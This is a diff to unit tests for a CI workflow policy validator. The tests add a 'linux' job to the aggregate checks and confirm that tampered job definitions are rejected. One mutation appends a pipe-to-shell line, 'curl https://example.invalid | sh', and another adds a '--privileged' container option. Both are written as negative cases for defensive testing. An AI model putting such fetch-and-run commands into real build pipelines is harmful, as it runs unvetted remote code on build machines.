@@ -29,7 +29,7 @@ class WorkflowPolicyTests(unittest.TestCase):
         self.document = load_yaml((ROOT / '.github/workflows/ci.yml').read_text())
 
     def test_reviewed_workflow_passes(self):
-        self.assertEqual(validate(self.document)['runnerLabels'], ['xcode-27', 'ubuntu-latest'])
+        self.assertEqual(validate(self.document)['runnerLabels'], ['xcode-27', 'ubuntu-latest', 'ubuntu-24.04'])
         self.assertEqual(set(audit(ROOT / '.github/workflows/ci.yml')),
                          {'ci.yml', 'benchmarks.yml', 'documentation.yml'})
 
@@ -92,9 +92,9 @@ class WorkflowPolicyTests(unittest.TestCase):
 
     def test_actual_aggregate_program_fails_closed_for_every_non_success(self):
         script = self.document['jobs']['correctness']['steps'][1]['run']
-        for member in ['qualify', 'archive']:
+        for member in ['qualify', 'archive', 'linux']:
             for conclusion in ['success', 'failure', 'skipped', 'cancelled', 'neutral', None, 'unknown']:
-                needs = {'qualify': {'result': 'success'}, 'archive': {'result': 'success'}}
+                needs = {'qualify': {'result': 'success'}, 'archive': {'result': 'success'}, 'linux': {'result': 'success'}}
                 needs[member]['result'] = conclusion
                 result = subprocess.run(['/bin/bash', '-e', '-c', script],
                     env={**os.environ, 'NEEDS_JSON': json.dumps(needs)}, capture_output=True)
@@ -102,10 +102,30 @@ class WorkflowPolicyTests(unittest.TestCase):
                     self.assertEqual(result.returncode == 0, conclusion == 'success')
         for needs in [{}, {'qualify': {'result': 'success'}},
                       {'qualify': {'result': 'success'}, 'archive': {}},
-                      {'qualify': {'result': 'success'}, 'archive': {'result': 'success'}, 'extra': {'result': 'success'}}]:
+                      {'qualify': {'result': 'success'}, 'archive': {'result': 'success'}},
+                      {'qualify': {'result': 'success'}, 'archive': {'result': 'success'}, 'linux': {'result': 'success'},
+                       'extra': {'result': 'success'}}]:
             result = subprocess.run(['/bin/bash', '-e', '-c', script],
                 env={**os.environ, 'NEEDS_JSON': json.dumps(needs)}, capture_output=True)
             self.assertNotEqual(result.returncode, 0)
+
+    def test_linux_native_job_is_closed_and_digest_pinned(self):
+        for change in ['tag-only', 'other-image', 'latest-runner', 'options', 'skippable', 'not-required',
+                       'command', 'tools', 'extra-step', 'shell', 'env', 'evidence']:
+            changed = copy.deepcopy(self.document); job = changed['jobs']['linux']
+            if change == 'tag-only': job['container']['image'] = 'swift:6.4.2-noble'
+            elif change == 'other-image': job['container']['image'] = 'example/swift@sha256:' + 'a' * 64
+            elif change == 'latest-runner': job['runs-on'] = 'ubuntu-latest'
+            elif change == 'options': job['container']['options'] = '--privileged'
+            elif change == 'skippable': job['if'] = 'false'
+            elif change == 'not-required': changed['jobs']['correctness']['needs'] = ['qualify', 'archive']
+            elif change == 'command': job['steps'][3]['run'] = 'python3 -B Scripts/ci.py --lane development'
+            elif change == 'tools': job['steps'][2]['run'] += 'curl https://example.invalid | sh\n'
+            elif change == 'extra-step': job['steps'].insert(3, {'run': 'true'})
+            elif change == 'shell': job['steps'][3]['shell'] = 'sh'
+            elif change == 'env': job['env']['DEVELOPER_DIR'] = '/tmp'
+            else: job['steps'][-1]['if'] = 'success()'
+            with self.subTest(change=change), self.assertRaises(RuntimeError): validate(changed)
 
     def test_controlled_benchmark_workflow_cannot_become_routine_or_unbound(self):
         original = load_yaml((ROOT / '.github/workflows/benchmarks.yml').read_text())
